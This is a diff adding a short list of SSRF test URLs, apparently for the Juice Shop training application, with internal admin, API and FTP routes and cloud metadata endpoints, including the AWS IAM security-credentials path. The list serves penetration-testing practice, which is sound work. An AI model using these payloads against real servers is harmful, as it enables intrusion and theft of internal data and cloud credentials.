@@ -1,0 +1,19 @@
+# SSRF target URLs — try as a server-side fetched URL (profile picture, import, webhook).
+# Juice Shop: set the profile picture URL to an internal admin route; the server fetches it.
+
+http://localhost:3000/administration
+http://localhost:3000/api
+http://localhost:3000/ftp
+http://127.0.0.1:3000/administration
+http://127.0.0.1:3000/api
+http://[::1]:3000/administration
+http://0.0.0.0:3000/administration
+http://localhost/administration
+http://localhost:3000/rest/admin/application-version
+http://localhost:3000/rest/admin/application-configuration
+
+# --- cloud metadata (general, only if the target is cloud-hosted) ---
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://metadata.google.internal/computeMetadata/v1/
+http://100.100.100.200/latest/meta-data/
